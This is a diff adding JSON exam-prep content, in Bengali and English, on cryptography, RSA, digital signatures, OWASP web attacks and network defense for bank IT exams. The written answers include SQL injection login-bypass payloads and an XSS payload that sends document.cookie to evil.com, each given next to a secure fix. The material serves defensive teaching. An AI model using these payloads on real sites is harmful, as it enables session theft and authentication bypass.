+            "Symmetric Key Cryptography: এনক্রিপশন ও ডিক্রিপশনে **একই গোপন কী** ব্যবহৃত হয়। উদাহরণ: AES (128/192/256-bit — বর্তমান গোল্ড স্ট্যান্ডার্ড), 3DES, ChaCha20। সুবিধা: অত্যন্ত দ্রুত (বড় ডেটা এনক্রিপশনে সেরা); অসুবিধা: Key Distribution সমস্যা।",
+            "Asymmetric (Public-Key) Cryptography: দুটি গাণিতিকভাবে যুক্ত কী — Public Key (সবার জন্য উন্মুক্ত) ও Private Key (শুধু মালিকের কাছে গোপন)। উদাহরণ: RSA (বড় মৌলিক সংখ্যার উৎপাদক বিশ্লেষণের কঠোরতার ওপর ভিত্তি), ECC (ছোট কী-তে সমান নিরাপত্তা), Diffie-Hellman (কী এক্সচেঞ্জ)।",
+            "Cryptographic Hash Functions: যেকোনো দৈর্ঘ্যের ডেটাকে নির্দিষ্ট দৈর্ঘ্যের (যেমন SHA-256 = 256-bit) একমুখী (One-way) ডাইজেস্টে রূপান্তর করে। বৈশিষ্ট্য: Pre-image resistant, Collision resistant, Avalanche Effect (১ বিট বদলালে পুরো হ্যাশ বদলে যায়)। পাসওয়ার্ড স্টোর করতে Salted `bcrypt`/`Argon2` ব্যবহৃত হয় (কখনোই প্লেইনটেক্সট বা শুধু MD5 নয়!)।",
+            "Digital Signature vs Confidentiality: গোপনীয়তার জন্য প্রেরক **প্রাপকের Public Key** দিয়ে এনক্রিপ্ট করে; আর Digital Signature-এর জন্য প্রেরক ডেটার Hash-কে **নিজের Private Key** দিয়ে সাইন করে (যাতে সবাই প্রেরকের Public Key দিয়ে যাচাই করতে পারে)!"
+          ]
+        },
+        {
+          "heading": "Web Application Attacks (OWASP Top 10) & Defenses",
+          "body": "অনলাইন ব্যাংকিং ও সরকারি ওয়েব পোর্টালগুলোতে সবচেয়ে বেশি ঘটে এই ৪টি অ্যাটাক — প্রতিটি অ্যাটাকের মেকানিজম ও প্রতিরোধ পরীক্ষায় আসে।",
+          "bullets": [
+            "SQL Injection (SQLi): ইউজার ইনপুটে ক্ষতিকর SQL (যেমন `' OR '1'='1`) ঢুকিয়ে ডেটাবেজ হ্যাক করা। প্রতিরোধ: **Parameterized Queries (Prepared Statements)** ও ORM ব্যবহার করা।",
+            "Cross-Site Scripting (XSS): ওয়েব পেজে ক্ষতিকর JavaScript ঢুকিয়ে অন্য ইউজারের ব্রাউজারে রান করানো (সেশন কুকি চুরি)। প্রতিরোধ: Output Encoding/Escaping, Content Security Policy (CSP), `HttpOnly` কুকি ফ্ল্যাগ।",
+            "Cross-Site Request Forgery (CSRF): লগইন থাকা ইউজারকে ধোঁকা দিয়ে তার ব্রাউজার থেকে অজান্তে ব্যাংক ট্রান্সফার রিকোয়েস্ট পাঠিয়ে নেওয়া। প্রতিরোধ: **Anti-CSRF Token** এবং `SameSite=Strict/Lax` কুকি।",
+            "Phishing & MITM: Phishing হলো ভুয়া ইমেইল/ওয়েবসাইটে পাসওয়ার্ড হাতিয়ে নেওয়া (প্রতিরোধ: MFA/2FA ও সচেতনতা); Man-in-the-Middle (MITM) হলো যোগাযোগের মাঝখানে আড়ি পাতা বা পরিবর্তন (প্রতিরোধ: HTTPS/TLS এবং Certificate Pinning)।"
+          ]
+        },
+        {
+          "heading": "Network Defense — HTTPS/TLS, Firewalls, IDS/IPS, VPN & DMZ",
+          "body": "ব্যাংকের নেটওয়ার্ক সুরক্ষায় Defense-in-Depth (বহুস্তরীয় নিরাপত্তা) নীতি প্রয়োগ করা হয়।",
+          "bullets": [
+            "HTTPS (HTTP over TLS): হাইব্রিড ক্রিপ্টোগ্রাফি ব্যবহার করে — শুরুতে TLS Handshake-এ Asymmetric (RSA/ECDHE) + CA Digital Certificate দিয়ে নিরাপদে একটি Session Key বিনিময় হয়, তারপর পুরো ডেটা দ্রুত Symmetric (AES-GCM) দিয়ে এনক্রিপ্ট হয়!",
+            "Firewall Types: Packet-Filtering (Stateless — IP/Port দেখে), Stateful Inspection (সংযোগের স্টেট মনে রাখে), WAF (Web Application Firewall — L7 HTTP ট্রাফিকে SQLi/XSS আটকায়)।",
+            "IDS vs IPS: IDS (Intrusion Detection System) কেবল সন্দেহজনক ট্রাফিক শনাক্ত করে অ্যালার্ট দেয় (Passive); IPS (Intrusion Prevention System) ইন-লাইন বসে অ্যাটাক সরাসরি ব্লক করে (Active)!",
+            "DMZ (Demilitarized Zone) ও VPN: পাবলিক ওয়েব/মেইল সার্ভারগুলোকে অভ্যন্তরীণ কোর ব্যাংকিং নেটওয়ার্ক থেকে বিচ্ছিন্ন রাখতে DMZ সাবনেটে রাখা হয়। VPN (IPsec বা SSL/TLS) পাবলিক ইন্টারনেটের ওপর এনক্রিপ্টেড টানেল তৈরি করে।"
+          ]
+        }
+      ],
+      "tables": [
+        {
+          "title": "Symmetric vs Asymmetric Encryption vs Cryptographic Hashing",
+          "headers": [
+            "Property",
+            "Symmetric (AES, DES)",
+            "Asymmetric (RSA, ECC)",
+            "Hashing (SHA-256, bcrypt)"
+          ],
+          "rows": [
+            [
+              "Number of Keys",
+              "1 Shared Secret Key",
+              "2 Keys (Public + Private pair)",
+              "0 Keys (Keyless one-way function)"
+            ],
+            [
+              "Reversible?",
+              "Yes (Decrypted with same key)",
+              "Yes (Decrypted with paired key)",
+              "NO (Irreversible / One-way)"
+            ],
+            [
+              "Speed",
+              "Very Fast (Bulk data)",
+              "Slow (100x–1000x slower)",
+              "Fast (or intentionally slow for bcrypt)"
+            ],
+            [
+              "Primary Use",
+              "Data Confidentiality (TLS data, disk)",
+              "Key Exchange, Digital Signature",
+              "Password Storage, File Integrity"
+            ]
+          ]
+        },
+        {
+          "title": "Major Cyber Attacks & Primary Defenses (Bank IT Must-Know)",
+          "headers": [
+            "Attack",
+            "Target / Layer",
+            "How It Works",
+            "Primary Defense"
+          ],
+          "rows": [
+            [
+              "SQL Injection (SQLi)",
+              "Backend Database",
+              "Injects malicious SQL via unvalidated inputs",
+              "Parameterized Queries (Prepared Statements)"
+            ],
+            [
+              "XSS (Cross-Site Scripting)",
+              "Victim's Browser",
+              "Executes injected JavaScript to steal cookies/DOM",
+              "Output Encoding, CSP, HttpOnly Cookies"
+            ],
+            [
+              "CSRF",
+              "Authenticated Session",
+              "Tricks logged-in user's browser into forged requests",
+              "Anti-CSRF Tokens + SameSite Cookies"
+            ],
+            [
+              "DDoS",
+              "Availability (L3/L4/L7)",
+              "Floods server with botnet traffic to exhaust resources",
+              "Rate Limiting, Anycast CDN, Scrubbing/WAF"
+            ],
+            [
+              "MITM / Eavesdropping",
+              "Network Transit",
+              "Intercepts/alters unencrypted traffic on wire/Wi-Fi",
+              "HTTPS (TLS 1.3), VPN, HSTS"
+            ],
+            [
+              "ARP Spoofing",
+              "LAN (Layer 2)",
+              "Sends fake ARP replies linking attacker MAC to gateway IP",
+              "Dynamic ARP Inspection (DAI), Static ARP"
+            ]
+          ]
+        }
+      ],
+      "formulas": [
+        {
+          "name": "RSA Key Generation",
+          "eq": "1. Choose primes p, q → n = p × q\n2. Euler Totient: φ(n) = (p - 1)(q - 1)\n3. Choose e: 1 < e < φ(n) and gcd(e, φ(n)) = 1\n4. Private key d: e × d ≡ 1 (mod φ(n))"
+        },
+        {
+          "name": "RSA Encryption & Decryption",
+          "eq": "Public Key = (e, n)  |  Private Key = (d, n)\nEncrypt: C = M^e mod n\nDecrypt: M = C^d mod n"
+        },
+        {
+          "name": "Digital Signature vs Encryption Key Rule",
+          "eq": "Confidentiality: Encrypt with RECEIVER'S Public Key → Receiver decrypts with Private Key\nDigital Signature: Sign Hash with SENDER'S Private Key → Anyone verifies with Sender's Public Key"
+        },
+        {
+          "name": "CIA Triad + Non-Repudiation",
+          "eq": "Confidentiality → Encryption (AES/TLS)\nIntegrity → Hashing / HMAC (SHA-256)\nAvailability → Redundancy / DDoS Protection\nNon-Repudiation → Digital Signature (RSA/ECDSA)"
+        },
+        {
+          "name": "Symmetric Key Count for n Users",
+          "eq": "Symmetric needs n(n - 1) / 2 shared secret keys\nAsymmetric needs only 2n keys (n key pairs)!"
+        },
+        {
+          "name": "Secure Password Storage Rule",
+          "eq": "Stored Value = Hash(Password + Unique Random Salt)\nRecommended Algorithms: Argon2id, bcrypt, PBKDF2 (Never MD5/SHA-1!)"
+        }
+      ],
+      "workedExamples": [
+        {
+          "title": "Complete RSA Key Generation, Encryption & Decryption Walkthrough",
+          "problem": "Perform RSA encryption and decryption for message M = 5 using primes p = 3, q = 11, and public exponent e = 7.",
+          "steps": "Step 1 — Compute Modulus n and Totient φ(n):\n  n = p × q = 3 × 11 = 33\n  φ(n) = (p - 1)(q - 1) = (3 - 1)(11 - 1) = 2 × 10 = 20\n\nStep 2 — Verify e and Compute Private Key d:\n  gcd(e, φ(n)) = gcd(7, 20) = 1 (Valid!)\n  Find d such that (7 × d) mod 20 = 1:\n    Try d = 3 → 7 × 3 = 21 ≡ 1 (mod 20) → d = 3.\n  Public Key = (7, 33) | Private Key = (3, 33)\n\nStep 3 — Encrypt Plaintext M = 5:\n  C = M^e mod n = 5^7 mod 33\n  - 5² = 25\n  - 5³ = 125 = (3 × 33) + 26 ≡ 26 ≡ -7 (mod 33)\n  - 5⁶ = (-7)² = 49 ≡ 16 (mod 33)\n  - 5⁷ = 16 × 5 = 80 = (2 × 33) + 14 ≡ 14 (mod 33)\n  Ciphertext C = 14\n\nStep 4 — Decrypt Ciphertext C = 14:\n  M = C^d mod n = 14³ mod 33\n  - 14² = 196 = (5 × 33) + 31 ≡ -2 (mod 33)\n  - 14³ = (-2) × 14 = -28 ≡ 5 (mod 33)\n  Recovered Plaintext M = 5 (Verified!)"
+        },
+        {
+          "title": "Digital Signature Generation & Verification Workflow",
+          "problem": "Show step-by-step how Bank Manager Alice digitally signs a fund transfer instruction M and how Central Server Bob verifies its authenticity and integrity.",
+          "steps": "Signing Phase (at Sender Alice):\n  1. Alice computes a fixed-size hash digest of message M:\n       H1 = SHA-256(M)\n  2. Alice encrypts H1 using ALICE'S PRIVATE KEY (K_priv_A):\n       Signature S = Encrypt(H1, K_priv_A)\n  3. Alice sends (M, S) to Bob.\n\nVerification Phase (at Receiver Bob):\n  4. Bob independently computes the hash of received message M:\n       H2 = SHA-256(M)\n  5. Bob decrypts Signature S using ALICE'S PUBLIC KEY (K_pub_A):\n       H1_decrypted = Decrypt(S, K_pub_A)\n  6. Bob compares H2 == H1_decrypted:\n       - If EQUAL → Message is unaltered (Integrity), genuinely from Alice (Authentication), and Alice cannot deny sending it (Non-Repudiation)!\n       - If NOT EQUAL → Message was tampered with OR forged → Reject!"
+        }
+      ],
+      "setterTraps": [
+        "Security Trap #1 (Hashing vs Encryption): Hashing (SHA-256, bcrypt) একমুখী (One-way — ডিক্রিপ্ট করা যায় না); Encryption (AES, RSA) দ্বিমুখী (কী দিয়ে ডিক্রিপ্ট করা যায়)!",
+        "Bank IT Trap #2 (Digital Signature Key): Digital Signature তৈরি করতে প্রেরকের **Private Key** (Public Key নয়!) ব্যবহৃত হয় এবং যাচাই করতে প্রেরকের **Public Key** ব্যবহৃত হয়!",
+        "Crypto Trap #3 (Why HTTPS Uses Both): অনেকে ভাবেন HTTPS পুরো ডেটা RSA দিয়ে এনক্রিপ্ট করে — ভুল! RSA শুধু হ্যান্ডশেকে Session Key আদান-প্রদান করে; আসল ট্রাফিক দ্রুত Symmetric **AES** দিয়ে এনক্রিপ্ট হয়!",
+        "Malware Trap #4 (Virus vs Worm): Virus ছড়াতে হোস্ট ফাইল/ইউজার অ্যাকশন লাগে; কিন্তু **Worm** কোনো হোস্ট ফাইল ছাড়াই নেটওয়ার্কে নিজে নিজে রেপ্লিকেট করে ছড়ায়!"
+      ],
+      "uncommonFramework": "সাইবার সিকিউরিটির যেকোনো লিখিত প্রশ্ন (যেমন 'ব্যাংকের ওয়েব অ্যাপ্লিকেশন কীভাবে সুরক্ষিত করবেন?') ৪টি স্তরে সাজিয়ে লিখুন:\n১) Network Layer: Firewall + WAF + DMZ + IDS/IPS + TLS 1.3;\n২) Application Layer: Prepared Statements (SQLi), Output Encoding/CSP (XSS), Anti-CSRF Tokens;\n৩) Identity & Access: MFA/2FA + RBAC + Salted bcrypt Passwords;\n৪) Governance & Resilience: Audit Logging, Encrypted Offline Backups (Ransomware defense) ও Regular Penetration Testing!",
+      "mcqs": [
+        {
+          "q": "Which of the following is an Asymmetric (Public-Key) cryptographic algorithm?",
+          "options": [
+            "AES",
+            "DES",
+            "RSA",
+            "SHA-256"
+          ],
+          "ans": 2,
+          "examTag": "BB AP / Cyber Security",
+          "exp": "RSA uses a Public/Private key pair (Asymmetric). AES and DES are Symmetric; SHA-256 is a one-way cryptographic Hash function."
+        },
+        {
+          "q": "Which security attack injects malicious SQL statements via unvalidated user input fields, and what is its best defense?",
+          "options": [
+            "DDoS — Firewall",
+            "SQL Injection — Parameterized Queries (Prepared Statements)",
+            "ARP Spoofing — HTTPS",
+            "Phishing — Compression"
+          ],
+          "ans": 1,
+          "examTag": "Bank Officer IT / BCS ICT",
+          "exp": "SQL Injection manipulates backend SQL queries; Parameterized Queries separate SQL code from user data completely."
+        },
+        {
+          "q": "To create a Digital Signature on a document, the sender encrypts the document's hash using:",
+          "options": [
+            "Receiver's Public Key",
+            "Receiver's Private Key",
+            "Sender's Private Key",
+            "A shared AES key"
+          ],
+          "ans": 2,
+          "examTag": "BUET CSE / BB AP",
+          "exp": "Signing with the Sender's Private Key proves only the sender could have produced it (Authentication + Non-Repudiation); anyone can verify with the Sender's Public Key."
+        },
+        {
+          "q": "Which type of malware self-replicates and spreads across a network WITHOUT needing to attach itself to a host file?",
+          "options": [
+            "Virus",
+            "Worm",
+            "Spyware",
+            "Adware"
+          ],
+          "ans": 1,
+          "examTag": "BCS Preli ICT / Bank IT",
+          "exp": "A Worm is a standalone self-replicating malware that spreads over networks independently, whereas a Virus requires a host file."
+        },
+        {
+          "q": "In RSA cryptography, if p = 7 and q = 11, what is the value of Euler's totient φ(n)?",
+          "options": [
+            "77",
+            "70",
+            "60",
+            "18"
+          ],
+          "ans": 2,
+          "examTag": "BUET CSE / BB AP",
+          "exp": "φ(n) = (p - 1)(q - 1) = (7 - 1)(11 - 1) = 6 × 10 = 60."
+        },
+        {
+          "q": "What is the key difference between an IDS and an IPS in network security?",
+          "options": [
+            "IDS blocks traffic; IPS only logs",
+            "IDS detects and alerts passively; IPS actively blocks/drops malicious traffic inline",
+            "Both are identical",
+            "IDS works only on Wi-Fi"
+          ],
+          "ans": 1,
+          "examTag": "Combined Bank Officer IT",
+          "exp": "IDS = Intrusion Detection System (monitoring & alerting); IPS = Intrusion Prevention System (inline active blocking)."
+        },
+        {
+          "q": "Why should a unique random 'Salt' be added to each user's password before hashing?",
+          "options": [
+            "To make decryption faster",
+            "To defend against precomputed Rainbow Table attacks and hide identical passwords",
+            "To reduce hash size",
+            "To bypass HTTPS"
+          ],
+          "ans": 1,
+          "examTag": "BB AP / Security",
+          "exp": "Salting ensures that even two users with the same password produce completely different hashes, defeating Rainbow Table lookups."
+        },
+        {
+          "q": "Which of the following is NOT one of the three pillars of the CIA Triad?",
+          "options": [
+            "Confidentiality",
+            "Integrity",
+            "Availability",
+            "Accounting"
+          ],
+          "ans": 3,
+          "examTag": "BCS ICT / Govt IT",
+          "exp": "CIA Triad = Confidentiality, Integrity, Availability. Accounting belongs to the AAA framework (Authentication, Authorization, Accounting)."
+        },
+        {
+          "q": "Which attack tricks an authenticated user's browser into sending an unauthorized state-changing request (e.g., fund transfer) to a trusted bank site?",
+          "options": [
+            "SQL Injection",
+            "CSRF (Cross-Site Request Forgery)",
+            "DNS Poisoning",
+            "Buffer Overflow"
+          ],
+          "ans": 1,
+          "examTag": "Bank IT / OWASP",
+          "exp": "CSRF exploits the browser's automatic inclusion of session cookies; mitigated using Anti-CSRF tokens and `SameSite` cookies."
+        },
+        {
+          "q": "How does HTTPS (TLS) combine Asymmetric and Symmetric encryption during a web session?",
+          "options": [
+            "Uses Asymmetric for all data transfer",
+            "Uses Symmetric to exchange RSA keys",
+            "Uses Asymmetric during handshake to securely exchange a session key, then Symmetric (AES) for fast bulk data encryption",
+            "Uses only SHA-256 for encryption"
+          ],
+          "ans": 2,
+          "examTag": "BUET CSE / BB AP",
+          "exp": "TLS leverages the best of both worlds: Public-Key crypto solves secure key exchange & authentication, while Symmetric AES handles high-speed data encryption."
+        }
+      ],
+      "written": [
+        {
+          "title": "BUET CSE / BB AP Written — RSA Cryptography Numerical",
+          "question": "In an RSA system, choose primes p = 5, q = 11, and public key exponent e = 3.\n(a) Compute the Public Key (e, n) and Private Key (d, n).\n(b) Encrypt plaintext M = 9 and verify decryption back to M = 9.",
+          "solution": "(a) Key Generation:\n  1. n = p × q = 5 × 11 = 55\n  2. φ(n) = (p - 1)(q - 1) = 4 × 10 = 40\n  3. Check gcd(3, 40) = 1 (Valid!)\n  4. Find d such that 3 × d ≡ 1 (mod 40):\n     3 × 27 = 81 = (2 × 40) + 1 ≡ 1 (mod 40) → d = 27.\n  Public Key  = (3, 55)\n  Private Key = (27, 55)\n\n(b) Encryption (M = 9):\n  C = 9³ mod 55 = 729 mod 55\n  Since 55 × 13 = 715, remainder = 729 - 715 = 14.\n  Ciphertext C = 14\n\nVerification — Decryption (C = 14, d = 27 = 16 + 8 + 2 + 1):\n  - 14¹ ≡ 14 (mod 55)\n  - 14² = 196 = 3×55 + 31 ≡ 31 (mod 55)\n  - 14⁴ = 31² = 961 = 17×55 + 26 ≡ 26 (mod 55)\n  - 14⁸ = 26² = 676 = 12×55 + 16 ≡ 16 (mod 55)\n  - 14¹⁶ = 16² = 256 = 4×55 + 36 ≡ 36 (mod 55)\n  Combine: 14²⁷ = 14¹⁶ × 14⁸ × 14² × 14¹\n    36 × 16 = 576 ≡ 26 (mod 55)\n    26 × 31 = 806 ≡ 36 (mod 55)\n    36 × 14 = 504 = 9×55 + 9 ≡ 9 (mod 55)\n  Recovered Plaintext M = 9 (Verified!)"
+        },
+        {
+          "title": "Bank IT Written — SQL Injection & XSS: Vulnerable Code vs Secure Fix",
+          "question": "Explain SQL Injection and Cross-Site Scripting (XSS) with a vulnerable example and exact secure mitigation for each.",
+          "solution": "1. SQL Injection (SQLi):\n   - Vulnerable Code:\n     query = \"SELECT * FROM Users WHERE user='\" + inputUser + \"' AND pass='\" + inputPass + \"'\";\n   - Attack Payload: inputUser = `admin' -- `\n     Resulting SQL: `SELECT * FROM Users WHERE user='admin' -- ' AND pass='...'` (Password check commented out!)\n   - Secure Fix (Parameterized Query / Prepared Statement):\n     PreparedStatement ps = conn.prepareStatement(\"SELECT * FROM Users WHERE user = ? AND pass = ?\");\n     ps.setString(1, inputUser); ps.setString(2, hashedPass);\n     (Database treats user input strictly as data, never executable SQL!)\n\n2. Cross-Site Scripting (XSS):\n   - Vulnerable Code: Directly rendering user comment into HTML: `<div>` + userComment + `</div>`\n   - Attack Payload: `<script>fetch('https://evil.com/steal?c=' + document.cookie)</script>`\n   - Secure Fix:\n     (a) Context-aware Output Encoding (`<` → `&lt;`, `>` → `&gt;`).\n     (b) Set `HttpOnly` flag on session cookies so JS cannot read `document.cookie`.\n     (c) Enforce a strict Content-Security-Policy (CSP) HTTP header."
+        },
+        {
+          "title": "BB AP Written — Role of Certificate Authority (CA) & Hybrid Crypto in HTTPS",
+          "question": "Explain step-by-step how HTTPS prevents Man-in-the-Middle (MITM) attacks using Digital Certificates (CA) and Hybrid Cryptography.",
+          "solution": "1. Preventing MITM via Digital Certificates (PKI):\n   - When a browser connects to `https://bank.com`, the server sends its X.509 Digital Certificate containing its domain name, Public Key, and a Digital Signature signed by a trusted Certificate Authority (CA).\n   - The browser verifies the CA signature using pre-installed Root CA public keys. An attacker cannot forge a valid certificate for `bank.com`, defeating MITM impersonation.\n\n2. Hybrid Cryptography during TLS Handshake:\n   - Step 1 (ClientHello / ServerHello): Client & Server agree on TLS version (e.g., TLS 1.3) and Cipher Suite.\n   - Step 2 (Key Exchange — Asymmetric): Client and Server use ECDHE/RSA to securely establish a shared secret Symmetric Session Key.\n   - Step 3 (Encrypted Data — Symmetric): All HTTP requests and responses are encrypted with fast Symmetric encryption (e.g., AES-256-GCM) with authenticated integrity tags.\n\nResult: Confidentiality (AES) + Integrity (GCM/HMAC) + Server Authentication (CA Certificate) at high speed!"
+        }
+      ]
+    }
+  ]
+}
